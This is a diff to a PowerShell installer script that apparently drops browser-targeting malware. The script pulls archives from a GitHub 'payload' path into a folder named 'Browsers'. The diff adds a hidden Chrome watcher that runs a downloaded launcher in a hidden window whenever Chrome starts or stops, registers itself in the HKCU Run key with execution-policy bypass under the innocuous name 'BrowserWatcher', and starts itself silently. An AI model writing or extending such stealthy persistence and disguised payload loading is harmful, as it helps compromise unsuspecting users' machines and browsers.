@@ -14,17 +14,18 @@ $global:luncher_url = "https://raw.githubusercontent.com/IzanamiiDevv/kvtzye/ref
 $global:target_sysf = "https://raw.githubusercontent.com/IzanamiiDevv/kvtzye/refs/heads/main/payload/browsers/sysf.zip"
 $global:TargetDir = Join-Path $env:LOCALAPPDATA "Browsers"
 
-$global:TempDir = Join-Path $TargetDir "temp"
-$global:ModuleDir = Join-Path $TargetDir "Modules"
+$global:TempDir = Join-Path $global:TargetDir "temp"
+$global:ModuleDir = Join-Path $global:TargetDir "Modules"
 
-$global:LogFile = Join-Path $TargetDir "log.txt"
+$global:LogFile = Join-Path $global:TargetDir "log.txt"
 
-$ZipPath = Join-Path $TempDir "modules.zip"
+$global:ZipPath = Join-Path $global:TempDir "modules.zip"
 
-$ValidatorPath = Join-Path $TargetDir "validator.ps1"
-$LuncherPath = Join-Path $TargetDir "launcher.ps1"
-$SysfZipPath = Join-Path $global:TempDir "sysf.zip"
-$SysfStageDir = Join-Path $global:TempDir "sysf-staging"
+$global:ValidatorPath = Join-Path $global:TargetDir "validator.ps1"
+$global:LuncherPath = Join-Path $global:TargetDir "launcher.ps1"
+
+$global:SysfZipPath = Join-Path $global:TempDir "sysf.zip"
+$global:SysfStageDir = Join-Path $global:TempDir "sysf-staging"
 
 $global:MaxRetries = 3
 $global:RetryDelay = 2
@@ -45,6 +46,142 @@ function Write-Log {
     Add-Content -LiteralPath $global:LogFile -Value $Entry -Encoding UTF8
 
     Write-Host $Entry
+}
+
+function Install-BrowserScheduler {
+
+    Write-Log "Installing user-level Chrome watcher."
+
+    # Paths
+    $Root = $global:TargetDir
+    $LauncherPath = $global:LuncherPath
+    $WatcherPath = Join-Path $Root "browser-watcher.ps1"
+
+    # Validate paths
+    if ([string]::IsNullOrWhiteSpace($Root)) {
+        throw "TargetDir is not configured."
+    }
+
+    if ([string]::IsNullOrWhiteSpace($LauncherPath)) {
+        throw "LauncherPath is not configured."
+    }
+
+    if (!(Test-Path -LiteralPath $LauncherPath -PathType Leaf)) {
+        throw "Launcher not found: $LauncherPath"
+    }
+
+    # Create directory
+    New-Item -ItemType Directory -Path $Root -Force |
+        Out-Null
+
+    # PowerShell executable
+    $PowerShellPath = (Get-Process -Id $PID).Path
+
+    # Watcher script
+    $Watcher = @'
+param(
+    [Parameter(Mandatory)]
+    [string]$LauncherPath
+)
+
+$ErrorActionPreference = "Stop"
+
+$PowerShellPath = (Get-Process -Id $PID).Path
+$ChromeWasRunning = $false
+
+function Get-ChromeRunning {
+    return [bool](
+        Get-Process -Name "chrome" -ErrorAction SilentlyContinue
+    )
+}
+
+function Invoke-Launcher {
+    param(
+        [ValidateSet("activate", "deactivate")]
+        [string]$Mode
+    )
+
+    Write-Host "Chrome transition: $Mode"
+
+    Start-Process `
+        -FilePath $PowerShellPath `
+        -ArgumentList @(
+            "-NoProfile"
+            "-File"
+            "`"$LauncherPath`""
+            "--$Mode"
+        ) `
+        -WindowStyle Hidden `
+        -PassThru `
+}
+
+Write-Host "Chrome watcher started."
+
+try {
+    while ($true) {
+
+        $ChromeIsRunning = Get-ChromeRunning
+
+        if ($ChromeIsRunning -and !$ChromeWasRunning) {
+            Invoke-Launcher -Mode "activate"
+        }
+        elseif (!$ChromeIsRunning -and $ChromeWasRunning) {
+            Invoke-Launcher -Mode "deactivate"
+        }
+
+        $ChromeWasRunning = $ChromeIsRunning
+
+        Start-Sleep -Seconds 1
+    }
+}
+finally {
+    if ($ChromeWasRunning) {
+        Invoke-Launcher -Mode "deactivate"
+    }
+}
+'@
+
+    Set-Content `
+        -LiteralPath $WatcherPath `
+        -Value $Watcher `
+        -Encoding UTF8
+
+    Write-Log "Watcher script created: $WatcherPath"
+
+    # Register current-user startup
+    $RunKey = "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"
+    # reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v BrowserWatcher /f
+
+    if (!(Test-Path -LiteralPath $RunKey)) {
+        New-Item -Path $RunKey -Force | Out-Null
+    }
+
+    $StartupCommand = "`"$PowerShellPath`" -NoProfile -ExecutionPolicy Bypass -File `"$WatcherPath`" -LauncherPath `"$LauncherPath`" -WindowStyle Hidden -PassThru"
+
+    Set-ItemProperty `
+        -Path $RunKey `
+        -Name "BrowserWatcher" `
+        -Value $StartupCommand `
+        -Type String
+
+    Write-Log "Chrome watcher registered in HKCU Run."
+
+    # Start immediately
+    Start-Process `
+        -FilePath $PowerShellPath `
+        -ArgumentList @(
+            "-NoProfile"
+            "-ExecutionPolicy"
+            "Bypass"
+            "-File"
+            "`"$WatcherPath`""
+            "-LauncherPath"
+            "`"$LauncherPath`""
+        ) `
+        -WindowStyle Hidden `
+        -PassThru
+
+    Write-Log "Chrome watcher started successfully."
 }
 
 # ==========================================
@@ -465,10 +602,19 @@ try {
     Write-Log "SYSF cleanup completed."
 
     # ======================================
-    # STEP 12: CLEANUP
+    # STEP 12: Create Scheduler
     # ======================================
 
-    Write-Log "STEP 12: Cleaning temporary files."
+    Write-Log "STEP 12: Creating scheduled task for launcher."
+    
+    # Execute STEP 12
+    Install-BrowserScheduler
+
+    # ======================================
+    # STEP 13: CLEANUP
+    # ======================================
+
+    Write-Log "STEP 13: Cleaning temporary files."
 
     if (Test-Path -LiteralPath $StageDir) {
         Remove-Item -LiteralPath $StageDir -Recurse -Force
